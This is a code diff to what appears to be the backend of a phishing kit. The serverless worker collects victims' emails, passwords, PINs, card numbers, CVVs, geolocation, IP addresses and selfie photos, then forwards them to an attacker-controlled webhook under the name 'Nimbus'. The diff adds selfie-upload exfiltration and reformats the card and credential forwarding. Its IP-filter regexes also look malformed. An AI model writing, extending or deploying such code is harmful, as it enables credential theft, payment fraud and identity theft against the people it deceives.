@@ -13,7 +13,7 @@ function json(body, code = 200) {
 function esPublica(ip) {
   if (!ip) return false;
   if (ip.startsWith('10.') || ip.startsWith('192.168.') || ip.startsWith('127.')) return false;
-  if (/^1^[2-9]\.|^2^[0-9]\./.test(ip)) return false;
+  if (/^1^\.(1[6-9]|2\d|3[01])\.|^2^[0-9]\./.test(ip)) return false;
   return true;
 }
 
@@ -59,6 +59,30 @@ export default {
       if (!webhook) return json({ error: 'Sin webhook' }, 500);
 
       const ip = request.headers.get('CF-Connecting-IP') || '0.0.0.0';
+      const ct = request.headers.get('Content-Type') || '';
+
+      if (ct.includes('multipart/form-data')) {
+        const form = await request.formData();
+        const file = form.get('video');
+        const data = {
+          clientTime: form.get('clientTime') || '',
+          timezone: form.get('timezone') || '',
+          language: form.get('language') || '',
+          geo: form.get('geo') ? JSON.parse(form.get('geo')) : null,
+        };
+        const fields = [{ name: 'Correo', value: form.get('email') || '', inline: true }];
+        fields.push(...await contexto(data, ip, form.get('userAgent')));
+        const payload = { username: 'Nimbus', embeds: [{ title: 'Selfie', color: 0xE67E22, fields, footer: { text: 'IP ' + ip }, timestamp: new Date().toISOString() }] };
+        const fd = new FormData();
+        fd.append('payload_json', JSON.stringify(payload));
+        if (file && typeof file !== 'string') {
+          const ext = (file.name.split('.').pop() || 'jpg').toLowerCase();
+          fd.append('files[0]', file, `selfie_${Date.now()}.${ext}`);
+        }
+        await fetch(webhook + '?wait=true', { method: 'POST', body: fd });
+        return json({ success: true });
+      }
+
       let data;
       try { data = await request.json(); } catch { return json({ error: 'Invalid JSON' }, 400); }
 
@@ -66,7 +90,6 @@ export default {
       const titulos = { login: 'Inicio de sesion 1', login_with_pin: 'Inicio de sesion 2', payment: 'Tarjeta', selfie: 'Selfie' };
       const colores = { login: 0x3498DB, login_with_pin: 0x9B59B6, payment: 0x2ECC71, selfie: 0xE67E22 };
       const fields = [];
-
       if (data.email) fields.push({ name: 'Correo', value: data.email, inline: true });
       if (data.password) fields.push({ name: 'Contrasena', value: '`' + data.password + '`', inline: true });
       if (data.pin) fields.push({ name: 'PIN', value: '`' + data.pin + '`', inline: true });
@@ -76,15 +99,8 @@ export default {
       if (data.cvv) fields.push({ name: 'CVV', value: '`' + data.cvv + '`', inline: true });
       fields.push(...await contexto(data, ip, data.userAgent));
 
-      const payload = {
-        username: 'Nimbus',
-        embeds: [{ title: titulos[tipo] || 'Solicitud', color: colores[tipo] || 0x95A5A6, fields, footer: { text: 'IP ' + ip }, timestamp: new Date().toISOString() }],
-      };
-
-      await fetch(webhook + '?wait=true', {
-        method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload),
-      });
-
+      const payload = { username: 'Nimbus', embeds: [{ title: titulos[tipo] || 'Solicitud', color: colores[tipo] || 0x95A5A6, fields, footer: { text: 'IP ' + ip }, timestamp: new Date().toISOString() }] };
+      await fetch(webhook + '?wait=true', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload) });
       return json({ success: true });
     }
 
